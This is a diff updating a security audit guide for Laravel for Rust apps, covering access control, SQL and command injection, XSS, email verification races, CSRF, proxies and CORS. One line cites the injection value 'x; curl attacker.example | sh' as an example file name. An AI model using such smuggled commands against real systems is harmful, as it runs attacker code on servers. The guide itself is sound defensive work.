@@ -1,6 +1,6 @@
 # Laravel for Rust Audit - Complete Guide
 
-**Version:** 1.0.4
+**Version:** 1.0.5
 **Laravel for Rust:** 0.1.x (tested 0.1.4)
 **Rust:** 1.99+
 **Organization:** AsyrafHussin
@@ -53,14 +53,14 @@ A rule's impact says how early to look. Grade each finding by what you demonstra
 
 ## Steps
 
-1. **Confirm the stack and version.** `Cargo.toml` depends on `laravel-rust`. Read the exact version from `Cargo.lock`. Some starters do not commit a lock file; then run any `cargo` command once (it writes one), or read the version from the path that step 2 prints.
+1. **Confirm the stack and version.** `Cargo.toml` depends on `laravel-rust`. Read the exact version from `Cargo.lock`. Some starters do not commit a lock file. Then prefer the version the deployment built with (its lock file or build log); otherwise `cargo generate-lockfile` resolves one, or read the version from the path that step 2 prints. A freshly resolved version is what this checkout would build today, which may not be what production runs, so say which you used.
 2. **Read the docs for that version.** The crate bundles its guides. Run `.agents/skills/writing-laravel-rust-apps/scripts/docs-path.sh` (shipped with new apps) and read `<docs>/documentation.md`, then the guide for each area you audit. If the script is missing, the docs are in the `docs/` folder of the `laravel-rust` package that `cargo metadata` lists.
 3. **Map the routes.** `laravel route:list --json` (or `cargo run -- route:list --json`) lists every route as an object with `methods` (an array), `uri`, `handler` and `middleware`, such as `laravel::auth::middleware::Authenticate` and `laravel::session::forgery::PreventRequestForgery`. It does **not** show `scope_bindings`, so read the route files in `src/routes/` for nested routes.
 4. **Know the framework's own routes.** These appear in the list and are not findings by themselves:
    - `/_workflow/resume` has no middleware; it checks the signature of each resume and webhook link itself. Anyone holding a link can use it, so sensitive approvals sent this way are candidates for `access-signed-urls`
    - `/broadcasting/auth` runs in the `web` group and authorizes each channel with the callbacks in `src/routes/channels.rs` (see `access-broadcast-channels`)
    - `/up` is the health check
-5. **Run clippy with extra lints.** The default `cargo clippy` reports none of the patterns in this skill. These lints surface candidates for `runtime-panics-and-ignored-results` and `test-bind-fakes`:
+5. **Run clippy with extra lints.** The default `cargo clippy` warns about a bare unused `Result` or fake, but not about `unwrap()`, `expect()` or a value dropped with `let _ =`, which are the forms these rules look for. These lints surface candidates for `runtime-panics-and-ignored-results` and `test-bind-fakes`:
 
 ```bash
 cargo clippy --all-targets -- -W clippy::unwrap_used -W clippy::expect_used -W clippy::let_underscore_must_use
@@ -78,7 +78,7 @@ cargo clippy --all-targets -- -W clippy::unwrap_used -W clippy::expect_used -W c
 | `axum::extract`, `laravel::axum` | `input-laravel-extractors` |
 | `client_name`, `client_extension`, `client_content_type`, `store_as`, `File::new`, `File::download` | `input-uploads` |
 | `Process::shell`, `client::get(format!`, `client::post(format!` | `input-shell-and-http-urls` |
-| `\|safe`, `\|tojson` in `resources/views/`; `Html::raw`, `with_html` in `src/` | `input-template-escaping` |
+| `\|safe`, `\|tojson` in `resources/views/`; `Html::raw`, `with_html` in `src/`; `dangerouslySetInnerHTML` in `resources/js/` | `input-template-escaping` |
 | `props! {`, `Json(`, `data! {` with a model value; `HandleInertiaRequests::share` | `data-serialize-models` |
 | `auth.attempt`, `auth.validate`, registration, password reset and verification handlers | `auth-throttle-login` |
 | `RequireVerifiedEmail`, `MustVerifyEmail`, `email_verified_at`, `social::` | `auth-verified-email` |
@@ -172,7 +172,7 @@ Correctness candidates (a listener that never runs, a fake that does not interce
 - **Medium**: a real failure with narrow reach: a non-sensitive column leaks, brute force is possible but slow, a job or listener silently never runs
 - **Low**: a reachable `500` on bad input, a plain-text error page, disclosure of non-secret internals
 
-Never give a severity above what you demonstrated. A status code alone shows that input reached a query; reading data shows what an attacker gains.
+Never give a severity above what you demonstrated. A `500` alone does not show that input reached a query: middleware, extraction or the handler can fail first. The SQL in the error, or a result that changes with the input, shows it reached the query; reading data shows what an attacker gains.
 
 ## Incorrect
 
@@ -231,7 +231,7 @@ Three details for 0.1.4:
 
 - `acting_as` is a method on the test request, not on `Application`. Write `app.put(..).acting_as(&user)`; `app.acting_as(&user).put(..)` does not compile
 - Test requests send `Sec-Fetch-Site: same-origin`, which `PreventRequestForgery` lets through. To prove a CSRF finding, send the request as another site would, with `.header("sec-fetch-site", "cross-site")`
-- Cargo runs only test files directly in `tests/` (or `tests/<name>/main.rs`); a file in `tests/security/` never runs
+- Cargo discovers test targets only directly in `tests/` (and `tests/<name>/main.rs`). A file such as `tests/security/ownership.rs` runs only when a discovered target declares it as a module or `Cargo.toml` lists it as a `[[test]]` target; otherwise it never runs
 
 ## Incorrect
 
@@ -261,7 +261,20 @@ async fn another_user_cannot_update_a_post(app: Application) -> laravel::Result<
         .await
         .assert_forbidden();
 
-    app.assert_database_missing("posts", json!({ "id": post.id, "title": "hijacked" })).await;
+    // The row is still there, unchanged
+    app.assert_database_has("posts", json!({ "id": post.id, "title": post.title, "body": post.body }))
+        .await;
+
+    // The same user can update a post of their own, so the 403 is the ownership check,
+    // not a broken route or another gate (such as RequireVerifiedEmail) refusing this user
+    let own = Post::factory().for_(Post::user, &other).create().await?;
+    app.put(format!("/posts/{}", own.id))
+        .acting_as(&other)
+        .form([("title", "renamed"), ("body", "x")])
+        .await
+        .assert_redirect();
+
+    app.assert_database_has("posts", json!({ "id": own.id, "title": "renamed" })).await;
 
     Ok(())
 }
@@ -271,6 +284,7 @@ async fn another_user_cannot_update_a_post(app: Application) -> laravel::Result<
 
 - **Repeatable**: Anyone can run `cargo test another_user_cannot_update_a_post` and see the result
 - **Permanent**: The same test guards the fix from regressions
+- **Cannot pass by accident**: Checking the original values catches a denied request that still wrote or deleted the row, and the same user's update of their own post catches a route, or another gate such as `RequireVerifiedEmail`, that would refuse that user anyway
 
 Reference: `<docs>/testing.md` · `<docs>/authentication.md` (Testing) · Internal: `audit-verdicts`, `access-authorize-records`
 
@@ -414,14 +428,36 @@ route.scope_bindings().group(|route| {
 
 Laravel resolves the scoped child through a relationship between the two models, such as `#[belongs_to] user: BelongsTo<User>` on `Post`. With it, the same request returns `404`.
 
+Scoping only checks that the pair matches. Anyone signed in can still request a matching pair, so the handler authorizes the post and sends a shape, not the model:
+
+```rust
+use laravel::prelude::*;
+
+use crate::http::resources::PostSummary; // the allow-list struct from data-serialize-models
+use crate::models::{Post, PostPolicy, User};
+
+// ✅ The matching pair is only shown to a user the policy allows
+pub async fn show(
+    Authenticated(viewer): Authenticated<User>,
+    _user: User,
+    post: Post,
+) -> laravel::Result<Json<PostSummary>> {
+    viewer.authorize(PostPolicy::view, &post).await?;
+
+    Ok(Json(post.into()))
+}
+```
+
+Tested on laravel-rust 0.1.4: with `scope_bindings` and this handler, another user's matching pair got `403`, a mismatched pair `404`, and the owner `200` without `internal_note`.
+
 ## Why
 
 - **Closes the hole where the URL is defined**: Every handler on the route gets the check
-- **Still authorize the parent**: Scoping proves the post belongs to `{user}`; it does not prove the signed-in user may see `{user}`. Pair it with a policy (`access-authorize-records`)
+- **Still authorize the record**: Scoping proves the post belongs to `{user}`; it does not prove the signed-in user may see either. Pair it with a policy (`access-authorize-records`)
 - **Watch opt-outs**: A route inside a scoped group can opt out with `without_scoped_bindings`
-- **Prove it**: A test like the one in `audit-prove-with-tests` that requests another parent's child should get `404`
+- **Prove it**: A test like the one in `audit-prove-with-tests` that requests another parent's child should get `404`, and another user requesting a matching pair should get `403`
 
-Reference: `<docs>/models.md` (Nested models) · `<docs>/routing.md` (Nest a resource in its parent's module) · Internal: `access-authorize-records`
+Reference: `<docs>/models.md` (Nested models) · `<docs>/routing.md` (Nest a resource in its parent's module) · Internal: `access-authorize-records`, `data-serialize-models`
 
 ---
 
@@ -576,7 +612,7 @@ Tested on laravel-rust 0.1.4 (SQLite): a signed-in user read another user's data
 use laravel::prelude::*;
 use serde::{Deserialize, Serialize};
 
-use crate::models::Post;
+use crate::models::{Post, User};
 
 // ✅ The user picks a name; the code picks the column
 #[derive(Serialize, Deserialize, Enum, Default)]
@@ -593,19 +629,33 @@ pub struct PostFilters {
     pub sort: PostSort,
 }
 
-pub async fn index(Query(filters): Query<PostFilters>) -> laravel::Result<Json<Vec<Post>>> {
+#[derive(Serialize)]
+pub struct PostListItem {
+    pub id: i64,
+    pub title: String,
+}
+
+pub async fn index(
+    Authenticated(user): Authenticated<User>,
+    Query(filters): Query<PostFilters>,
+) -> laravel::Result<Json<Vec<PostListItem>>> {
     let order = match filters.sort {
         PostSort::Newest => Post::created_at.desc(),
         PostSort::Title => Post::title.asc(),
     };
 
-    let posts = Post::query().order_by(order).order_by(Post::id.desc()).get().await?;
+    let posts = Post::query()
+        .filter(Post::user_id.eq(user.id))
+        .order_by(order)
+        .order_by(Post::id.desc())
+        .get()
+        .await?;
 
-    Ok(Json(posts))
+    Ok(Json(posts.into_iter().map(|post| PostListItem { id: post.id, title: post.title }).collect()))
 }
 ```
 
-An unknown `?sort=` value falls back to the default, because `#[laravel::query]` is lenient for fields with a default. The injected request returns `200` with the newest posts.
+An unknown `?sort=` value falls back to the default, because `#[laravel::query]` is lenient for fields with a default. The injected request returns `200` with the caller's own posts, newest first. The list is limited to the caller's posts and to two columns, so fixing the sort does not leave the endpoint sending every user's rows (`data-serialize-models`).
 
 ## Why
 
@@ -614,7 +664,7 @@ An unknown `?sort=` value falls back to the default, because `#[laravel::query]`
 - **`AssertSqlSafe` is still fine** for strings built only from constants in your code, as in the docs' `max`/`min` example
 - **Plain column names are quoted, but still allow-list them**: passing user input to `order_by(..)` or `col(..)` is not SQL injection, because Laravel quotes every name. The docs warn it "can still expose columns users shouldn't be able to read or sort by", so report it as a lower-severity data exposure, not as injection
 
-Reference: `<docs>/queries.md` (Raw expressions) · `<docs>/requests.md` (query strings) · Internal: `audit-verdicts`
+Reference: `<docs>/queries.md` (Raw expressions) · `<docs>/requests.md` (Query string input) · Internal: `audit-verdicts`, `data-serialize-models`
 
 ---
 
@@ -665,7 +715,7 @@ pub async fn store_comment(Valid(input): Valid<NewComment>) -> String {
 }
 ```
 
-The same request now redirects back with an error on `body`, and a JSON client gets a structured `422`.
+The same request from a signed-in user now redirects back with an error on `body`, and a JSON client gets a structured `422` with the error on `body`.
 
 ## Why
 
@@ -701,7 +751,7 @@ pub struct UploadAvatar {
     pub avatar: UploadedFile,
 }
 
-// ❌ Any type, any size, stored under the name the browser sent
+// ❌ Any type, any size up to the form limit (16 MB by default), stored under the name the browser sent
 pub async fn upload(Valid(form): Valid<UploadAvatar>) -> laravel::Result<String> {
     let name = form.avatar.client_name().to_owned();
     let path = form.avatar.store_as("avatars", &name).disk("public").await?;
@@ -739,7 +789,7 @@ pub async fn upload(Valid(form): Valid<UploadAvatar>) -> laravel::Result<String>
 - **Real type checks**: Rules read the file's bytes, not its name
 - **Private by default**: Files that are not meant to be public belong on a private disk, served through a handler that authorizes the download
 
-Reference: `<docs>/requests.md` (Files) · `<docs>/validation.md` (Files) · `<docs>/filesystem.md` · Internal: `access-authorize-records`
+Reference: `<docs>/requests.md` (Files) · `<docs>/validation.md` (Files) · `<docs>/filesystem.md` · `<docs>/responses.md` (Files) · Internal: `access-authorize-records`
 
 ---
 
@@ -752,7 +802,7 @@ Reference: `<docs>/requests.md` (Files) · `<docs>/validation.md` (Files) · `<d
 - **Shell commands**: The docs warn: "Never interpolate untrusted input into a shell command. `Process::shell(format!(\"convert {name} thumbnail.png\"))` allows command injection." A name such as `x; curl attacker.example | sh` runs as the app's user
 - **Inherited secrets**: A child process inherits the app's environment, including `APP_KEY` and database credentials. The docs say to call `without_inheriting_env()` "when invoking untrusted programs"
 - **HTTP client URLs**: "Avoid interpolating user input into URLs with `format!`, since values like `../admin` can alter the target path." The request reaches a different path on that host, carrying any headers or tokens the code adds
-- **How to find it**: Grep for `Process::shell`, `Process::new` and `format!` inside `client::get(`, `client::post(` and the other client methods. Trace each interpolated value back to a request, a job payload or the database
+- **How to find it**: Grep for `Process::shell`, `Process::new`, `process::run` and `format!` inside `client::get(`, `client::post(` and the other client methods. Trace each interpolated value back to a request, a job payload or the database
 
 ## Incorrect
 
@@ -795,22 +845,33 @@ use laravel::http::client;
 use laravel::process::Process;
 use laravel::prelude::*;
 
+use crate::models::User;
+
 #[laravel::input]
 #[validate(authenticated)]
 pub struct Thumbnail {
-    #[validate(required, max_length(100))]
-    pub name: String,
+    #[validate(required, min_value(1))]
+    pub upload: u64,
 }
 
-// ✅ Each value is one argument; no shell, no inherited secrets
-pub async fn thumbnail(Valid(form): Valid<Thumbnail>) -> laravel::Result<String> {
-    let result = Process::new(["convert", form.name.as_str(), "thumbnail.png"])
+// ✅ The app builds the path; each value is one argument; no shell, no inherited secrets
+pub async fn thumbnail(
+    Authenticated(user): Authenticated<User>,
+    Valid(form): Valid<Thumbnail>,
+) -> laravel::Result<Response> {
+    // Only the caller's own uploads; `jpg:` stops ImageMagick guessing the format
+    let input = format!("jpg:storage/app/uploads/{}/{}.jpg", user.id, form.upload);
+
+    // png:- writes to standard output, so parallel requests share no output file
+    let result = Process::new(["convert", input.as_str(), "-thumbnail", "200x200", "png:-"])
         .without_inheriting_env()
         .env("PATH", "/usr/local/bin:/usr/bin:/bin")
         .run()
-        .await?;
+        .await?
+        .ensure_successful()?;
 
-    Ok(result.output().into_owned())
+    // Typed as PNG; bytes alone are sent as application/octet-stream
+    Ok(result.output_bytes().to_vec().with_header("content-type", "image/png"))
 }
 
 #[laravel::query]
@@ -829,15 +890,17 @@ pub async fn repo(Query(query): Query<RepoQuery>) -> laravel::Result<String> {
 }
 ```
 
-`url_parameters` "percent-encodes each parameter as a single path segment". With `without_inheriting_env()`, pass only the variables the program needs, such as `PATH` above, as the docs' example does.
+`url_parameters` "percent-encodes each parameter as a single path segment". With `without_inheriting_env()`, pass only the variables the program needs, such as `PATH` above, as the docs' example does. "A non-zero exit code returns `Ok(result)` rather than an error", so `ensure_successful()` is what stops a failed conversion from answering `200`. In a real app, look the upload up as a record the user may open (`access-authorize-records`) and use the path stored with it.
+
+Tested on laravel-rust 0.1.4 with `process::fake()`: `convert` got exactly the four arguments above, its output came back with `content-type: image/png`, a faked exit code `1` answered `500`, and `upload=x; ls` failed validation before anything ran.
 
 ## Why
 
 - **No shell to inject into**: `Process::new` passes each value as one argument, "where it is never interpreted by a shell"
 - **No path tricks**: `../` inside a path parameter stays text, not navigation
-- **Still validate**: An argument that starts with `-` can still be read as an option by some programs; allow-list values such as file names where you can
+- **The program still parses its arguments**: Without a shell, `convert` still reads options, format prefixes and file names in what it is given. A user-typed name can start with `-`, name another file, or pick a coder such as `msl:`. Let the user pick a record, build the path in code, and restrict ImageMagick's coders in its `policy.xml`
 
-Reference: `<docs>/processes.md` (Shell commands, Environment variables) · `<docs>/http-client.md` (URL parameters) · Internal: `input-raw-sql`
+Reference: `<docs>/processes.md` (Shell commands, Environment variables) · `<docs>/http-client.md` (URL parameters) · Internal: `input-raw-sql`, `access-authorize-records`
 
 ---
 
@@ -851,9 +914,9 @@ Reference: `<docs>/processes.md` (Shell commands, Environment variables) · `<do
   - `|safe`: "Only use `safe` on HTML you trust, since unescaped user input can inject scripts into your page"
   - `|tojson` in a double-quoted attribute: "Because `tojson` doesn't escape double quotes, user data could break out of the attribute"
 - **Impact**: Script runs in another user's browser with their session: stored XSS when the value comes from the database
-- **Where it applies**: Laravel for Rust views and templates (the root view `resources/views/app.html`, mail and other `.html` views). Inertia pages are React; for those, see `dangerouslySetInnerHTML` in the frontend review
+- **Where it applies**: Laravel for Rust views and templates (the root view `resources/views/app.html`, mail and other `.html` views). Inertia pages are React by default, but the docs also name Vue and Svelte; all three escape the text they render. There, the same hole is the adapter's raw-HTML escape hatch: `dangerouslySetInnerHTML` in React, `v-html` in Vue, `{@html ...}` in Svelte. Grep `resources/js/` for it and trace each value back to user input the same way, including HTML that a handler builds and sends as a prop
 - **From Rust code too**: `Html::raw(..)` sends HTML as written, whether a handler returns it or passes it to a view with `with_html`. The docs warn: "Never pass untrusted user input directly to `Html::raw` without escaping or sanitizing it first"
-- **How to find it**: Grep `resources/views/` for `|safe` and `|tojson`, and `src/` for `Html::raw` and `with_html`. For each, trace the value back to user input
+- **How to find it**: Grep `resources/views/` for `|safe` and `|tojson`, `src/` for `Html::raw` and `with_html`, and `resources/js/` for `dangerouslySetInnerHTML`, `v-html` or `{@html`. For each, trace the value back to user input
 
 ## Incorrect
 
@@ -954,10 +1017,11 @@ If a column must never leave the server on any page, mark it `#[serde(skip)]` on
 ## Why
 
 - **Allow-list, not deny-list**: A new column added to `Post` later stays private until someone adds it to the summary
+- **Columns, not records**: These handlers assume the viewer may see `post`, checked by a policy on the route or in the handler (`access-authorize-records`). The summary limits what is sent, not who can open it
 - **Provable**: `app.get(..).await.assert_inertia().missing("post.internal_note")` and `assert_json_missing_path("internal_note")` keep it that way
 - **Severity**: Grade by what the column holds and who can open the page. A leaked `internal_note` on a public page is not the same as a leaked email list
 
-Reference: `<docs>/models.md` (Serializing models) · `<docs>/responses.md` · `<docs>/inertia.md` · Internal: `audit-verdicts`
+Reference: `<docs>/models.md` (Serializing models) · `<docs>/responses.md` · `<docs>/inertia.md` · Internal: `audit-verdicts`, `access-authorize-records`
 
 ---
 
@@ -1042,7 +1106,7 @@ pub async fn login(auth: Auth<User>, login: ValidRequest<Login>) -> laravel::Res
 
 Tested on laravel-rust 0.1.4: of ten wrong passwords sent at the same moment, exactly five got `302` and five got `429`. A correct password still signs in and clears the counter.
 
-For registration and reset links, a route-level `Throttle::per_minute(..)` keyed by client is usually enough, since every request should count.
+For registration and reset links, a route-level `Throttle::per_minute(..)` is usually enough, since every request should count. Give each route its own `.bucket("..")`: routes "configured with the same limit share a counter per client", so a burst of registrations would also use up that client's reset-link quota.
 
 ## Why
 
@@ -1061,11 +1125,11 @@ Reference: `<docs>/authentication.md` (Throttling login attempts) · `<docs>/rat
 ## Why It Matters
 
 - **The middleware needs the derive**: "If `User` doesn't derive `MustVerifyEmail`, `RequireVerifiedEmail` allows every logged-in user through." The route list shows the middleware, so the gate looks present
-- **Changing the email keeps the old verification**: The docs say to "clear `email_verified_at` in the same update and send a new verification link to the updated address". Otherwise a user changes to an address they do not own and it still counts as verified
+- **Changing the email keeps the old verification**: The docs say to "clear `email_verified_at` in the same update and send a new verification link to the updated address". Otherwise a user changes to an address they do not own and it still counts as verified. A model update writes only the columns that differ from the loaded copy, so `email_verified_at: None` on a user loaded as unverified writes nothing for that column; see the race below the Correct example
 - **Social login linking**: Link a provider account to an existing user only by the address `profile.verified_email()` returns; matching on an unverified address lets someone sign in to another person's account. Two more checks from the docs:
   - Before linking an account whose email was never verified, clear its password. "Without that step, an attacker could register with someone else's email and a chosen password, wait for the real owner to sign in with Google, and then sign in using that password"
   - `verified_email` "trusts the provider's `email_verified` claim". On a provider someone else administers, such as a customer's Okta organization, that administrator decides what counts as verified, so link by email only through providers whose administrators you trust
-- **How to find it**: Grep for `RequireVerifiedEmail` and check that `User` derives `MustVerifyEmail`. Find every handler that writes `email` and check it also sets `email_verified_at: None` and sends a link. In `social::` callbacks, check which email field is matched against existing users, that an unverified account's password is cleared before linking, and which providers are trusted to link
+- **How to find it**: Grep for `RequireVerifiedEmail` and check that `User` derives `MustVerifyEmail`. Find every handler that writes `email` and check it also writes `email_verified_at` as `NULL` in the same statement and sends a link. In `social::` callbacks, check which email field is matched against existing users, that an unverified account's password is cleared before linking, and which providers are trusted to link
 
 ## Incorrect
 
@@ -1119,14 +1183,16 @@ pub struct User {
 }
 ```
 
-With the derive, the same request was redirected (`302`). The app also needs the two pages marked `#[laravel::auth::page(verification_notice)]` and `#[laravel::auth::page(verify_email)]`; without them, it refuses to start and names the missing page.
+With the derive, the same request was redirected (`302`) to the page marked `#[laravel::auth::page(verification_notice)]`. Without a notice page, or for a request that expects JSON, `RequireVerifiedEmail` answers `403` instead. The app must also mark a page `#[laravel::auth::page(verify_email)]` for the links to open; without it, the app refuses to start and names the missing page.
 
 When the email changes (`send_link` mails the user, so `User` needs the `impl From<&User> for Address` that the verification guide shows):
 
 ```rust
 use laravel::auth::EmailVerification;
+use laravel::db;
 use laravel::model::update;
 use laravel::prelude::*;
+use laravel::time::Timestamp;
 
 use crate::models::User;
 
@@ -1138,24 +1204,41 @@ pub struct UpdateEmail {
     pub email: String,
 }
 
-// ✅ The new address starts unverified and gets its own link
+// ✅ The new address starts unverified and gets its own link.
+// The locked, freshly loaded row lets one model update write both columns.
 pub async fn update_email(
-    Authenticated(mut user): Authenticated<User>,
+    Authenticated(user): Authenticated<User>,
     verification: EmailVerification<User>,
     Valid(form): Valid<UpdateEmail>,
 ) -> laravel::Result<Redirect> {
-    update!(user { email: &form.email, email_verified_at: None }).await?;
+    let changed = db::transaction(async |_| {
+        let mut row = User::query().lock_for_update().find_or_fail(user.id).await?;
+        if row.email == form.email {
+            return Ok(None); // nothing changed; a new link comes from the throttled resend route
+        }
+        update!(row { email: &form.email, email_verified_at: None::<Timestamp> }).await?;
+        Ok(Some(row))
+    })
+    .await?;
 
-    verification.send_link(&user).await?;
+    if let Some(user) = changed {
+        verification.send_link(&user).await?;
+    }
 
     Ok(Redirect::back())
 }
 ```
 
+The docs' `update!(user { email: &form.email, email_verified_at: None })` is not enough when a verification link for the old address is opened while the change runs. `update!` on a model writes only the columns that differ from the loaded copy: if the user was loaded unverified and the link verifies them before the update, `email_verified_at` is not written and the new address stays verified. Loading the row again with `lock_for_update` inside `db::transaction` closes that (open the transaction on the connection the `User` model uses: for a model with its own `connection`, call `db::connection("..")?.transaction(..)`, since only queries on the transaction's connection join it): the fresh copy holds the verification, so the one model update writes the email and `NULL` together, and the `updating` hook and `Updated<User>` listeners still run.
+
+The other order is in the framework: `EmailVerification::verify` checks the link against the email of the user it loaded, then saves `email_verified_at` by ID alone, so a link opened just before the change commits can mark the new address verified. Where verification gates something valuable, mark the `verify_email` page with your own handler built the same way: check the link with `request.validate_signature(&[])` and its `{id}` against the logged-in user, then inside a transaction on the `User` model's connection (`db::transaction` for the default one) load `let mut row = User::query().lock_for_update().find_or_fail(user.id).await?`, compare `{hash}` with the hex SHA-1 of that row's email in Rust (`cargo add sha1 hex`), which is byte-exact whatever the column's collation, answer `403` when they differ, and otherwise, if the row is still unverified, set the timestamp with `update!(row { email_verified_at: laravel::now() })`. Both windows are narrow; report them by what verification protects in the app. SQLite has no `FOR UPDATE` ("SQLite does not support row-level locks"); it allows one writer at a time, and the docs suggest retrying contested transactions with `db::transaction_with_attempts`.
+
+Tested on laravel-rust 0.1.4 on SQLite, with the steps run one after another (the lab did not run two requests at once, so the waiting on the lock is from the docs, not tested): a model update on a user loaded as unverified kept a verification that came in between, and a locked reload followed by one model update cleared it. A user loaded before the email changed and then marked verified by ID (the way `verify` saves) ended with the new address verified. Through the handlers: changing a verified address cleared the timestamp, dispatched `Updated<User>` with both columns and queued one link; submitting the same address kept the verification and queued no link; the lock-based verify handler answered `403` to the old address's link and to a link for the address in another case, and verified the new address through a model update.
+
 ## Why
 
 - **The gate does what the route list suggests**: Pages behind `RequireVerifiedEmail` are really limited to verified users
-- **Verification belongs to an address**: Clearing it on change keeps "verified" tied to the address the user proved they own
+- **Verification belongs to an address**: Clearing it in the same statement as the email keeps "verified" tied to the address the user proved they own; the lock-based verify handler closes the `verify` window above
 
 Reference: `<docs>/verification.md` · `<docs>/social-login.md` · Internal: `auth-throttle-login`
 
@@ -1169,7 +1252,7 @@ Reference: `<docs>/verification.md` · `<docs>/social-login.md` · Internal: `au
 
 - **Debug mode**: With `APP_DEBUG=true`, "server errors render a detailed page with the error, its causes, the route, and the request", and JSON errors include the error's type, file and line. `.env.example` turns it on for local development, so a production `.env` copied from it inherits it
 - **APP_KEY**: Laravel encrypts cookies, including the session cookie, with `APP_KEY`, signs URLs with it (signed routes, email verification links, workflow resume and webhook links), and `laravel::crypt` uses it for stored secrets. A key in Git is a key every reader of the repository has
-- **How to find it**: `git ls-files | grep -E '(^|/)\.env'` should list only `.env.example`; `git log --all -p -S APP_KEY=base64` finds a key that was committed and later removed. Production values live outside the repo, so mark them **Needs validation** unless you can see them (deploy config, Cloud environment, server env)
+- **How to find it**: `git ls-files | grep -E '(^|/)\.env'` should list only `.env.example`; `git log --all --name-only --format='%h %s' -G 'APP_KEY[[:space:]]*=[[:space:]]*[^[:space:]#]'` lists the commits that added, changed or removed a non-empty single-line `APP_KEY` value (a quoted value that spans lines changes on lines this search does not see), with their files but not the value. In a test repository it found keys written plain, as `export APP_KEY=`, with spaces around `=`, quoted (`APP_KEY="base64:..."`, as the encryption guide writes it) and raw without `base64:`, and skipped `APP_KEY=` left empty. It can also list lines that hold no key, such as `APP_KEY=""`, so open each hit (`-S` misses a commit that swaps one key for another). Report the commit and file, never the key itself. Production values live outside the repo, so mark them **Needs validation** unless you can see them (deploy config, Cloud environment, server env)
 
 ## Incorrect
 
@@ -1239,10 +1322,10 @@ pub fn configure() -> ApplicationBuilder {
 use laravel::Application;
 use laravel::foundation::ApplicationBuilder;
 
-// ✅ Only the load balancer's network may set X-Forwarded-*
+// ✅ Only the load balancers' own subnet may set X-Forwarded-*
 pub fn configure() -> ApplicationBuilder {
     Application::configure().with_middleware(|middleware, _| {
-        middleware.trust_proxies(["10.0.0.0/8"]);
+        middleware.trust_proxies(["10.0.1.0/28"]);
     })
 }
 ```
@@ -1250,7 +1333,8 @@ pub fn configure() -> ApplicationBuilder {
 ## Why
 
 - **Real client IPs**: Rate limits, login throttles and logs count the client, not the proxy
-- **No spoofing**: A client cannot pick its own IP when only the load balancer's network is trusted
+- **No IP spoofing**: With a list, Laravel reads `X-Forwarded-For` from the right and skips trusted addresses, so the client IP is the one the load balancer saw. That holds only if the load balancer appends the real peer, and if the list covers the load balancers alone: any other host inside it, such as another service on a broad range like the docs' `10.0.0.0/8`, can send its own headers
+- **Host and scheme still come from the header**: `X-Forwarded-Host` and `X-Forwarded-Proto` are read from their first value, so check the load balancer overwrites them rather than passing on the client's. That is outside the repo: **Needs validation**, as is whether the origin can be reached without going through the load balancer
 - **Pair with**: `auth-throttle-login`, whose key includes `request().ip()`
 
 Reference: `<docs>/middleware.md` (Trusting proxies) · `<docs>/requests.md` · Internal: `auth-throttle-login`
@@ -1285,7 +1369,7 @@ pub fn configure() -> ApplicationBuilder {
 }
 ```
 
-Tested on laravel-rust 0.1.4: a signed-in `POST` with `Sec-Fetch-Site: cross-site` and no token got `200` on a route with `without_middleware::<PreventRequestForgery>()`, and `419` on the same route with the middleware. The test client always sends the session; whether a browser would is the `SameSite` question above.
+Tested on laravel-rust 0.1.4: a signed-in `POST` with `Sec-Fetch-Site: cross-site` and no token got `200` on a route with `without_middleware::<PreventRequestForgery>()`, and `419` on the same route with the middleware. The test signs the user in with `acting_as`, which does not use the session cookie, so it proves what the middleware checks, not what a browser sends; whether a browser would send the cookie is the `SameSite` question above.
 
 ## Correct
 
@@ -1308,7 +1392,7 @@ Better still, move the webhook out of the `web` group into its own route file re
 
 - **Narrow**: One URI that authenticates itself by signature, instead of a wildcard over session routes
 - **Not a finding**: An exclusion on a route that only returns `404`, such as the fallback route in the `laravel/rust` skeleton
-- **Prove it**: Test requests send `Sec-Fetch-Site: same-origin`, so a plain test passes even with no protection. Send `.header("sec-fetch-site", "cross-site")`: a protected route answers `419`
+- **Prove it**: Test requests send `Sec-Fetch-Site: same-origin`, so a plain test passes even with no protection. Send `.header("sec-fetch-site", "cross-site")`: a route protected by the default middleware answers `419` (with `origin_only()`, `403`)
 - **Inertia and Axios already send the token** through the `XSRF-TOKEN` cookie, so excluding routes "to make the frontend work" is a sign of another bug
 
 Reference: `<docs>/csrf.md` · `<docs>/routing.md` · Internal: `access-authorize-records`
@@ -1356,7 +1440,7 @@ pub fn routes(route: &mut Router) {
 }
 ```
 
-For a web page that is the same for everyone, serve it from a route outside the `web` group, or use `.private()` instead of `.public()`, which lets only the browser keep it.
+For a web page that is the same for everyone, serve it from a route outside the `web` group, or use `.private()` instead of `.public()`, which lets only the browser keep it. `CacheHeaders` leaves a `Cache-Control` header that the handler already set, so check the header on the final response, not only the middleware; use `no-store` for pages the browser should not keep either.
 
 ## Why
 
@@ -1373,7 +1457,7 @@ Reference: `<docs>/middleware.md` (Cache headers) · `<docs>/routing.md` · Inte
 
 ## Why It Matters
 
-- **CORS with credentials**: `src/config/cors.rs` decides which origins may call `paths` from the browser. New apps allow any origin with `credentials: false`. Turning `credentials` on while `origins` stays `Allowed::Any` lets any site send the user's cookies and read the response
+- **CORS with credentials**: `src/config/cors.rs` decides which origins may call `paths` from the browser. New apps allow any origin with `credentials: false`. Turning `credentials` on while `origins` stays `Allowed::Any` lets any site read responses made with the user's cookies
 - **Default safety middleware removed or weakened in `src/app.rs`**:
   - `TrustHosts`: "Laravel builds absolute URLs, such as password reset links, from the request's host, so a forged `Host` header could point those links at another site." In production Laravel answers only the `APP_URL` host and its subdomains; removing the check, or a broad `trust_hosts([..])` list, undoes that
   - `SecurityHeaders`: sets `X-Frame-Options: SAMEORIGIN` and `X-Content-Type-Options: nosniff`. The docs say to remove it only "if your reverse proxy or CDN already manages security headers"
@@ -1414,7 +1498,7 @@ use laravel::config;
 use laravel::config::cors::{Allowed, Cors};
 use laravel::time::ToSpan;
 
-// ✅ Only the app's own frontend may send cookies and read responses
+// ✅ Only the app's own frontend may read responses made with the user's cookies
 #[config::section]
 fn cors() -> Cors {
     Cors {
@@ -1435,6 +1519,7 @@ The same request from `https://evil.example` got no `Access-Control-Allow-Origin
 ## Why
 
 - **Credentials need a short list**: Only origins you control should be able to read responses made with your users' cookies. If the API is token-based, leave `credentials` off
+- **CORS limits reading, not sending**: A browser can still send a simple cross-site request with cookies that the cookie's `SameSite` setting allows; CORS only hides the response. Writes still need authentication and CSRF protection (`config-csrf-exclusions`)
 - **Global middleware is the default for a reason**: Each removal should have a stated replacement (the proxy sets headers, the proxy checks hosts) that you can verify; otherwise it is a finding, or **Needs validation** when the replacement lives outside the repo
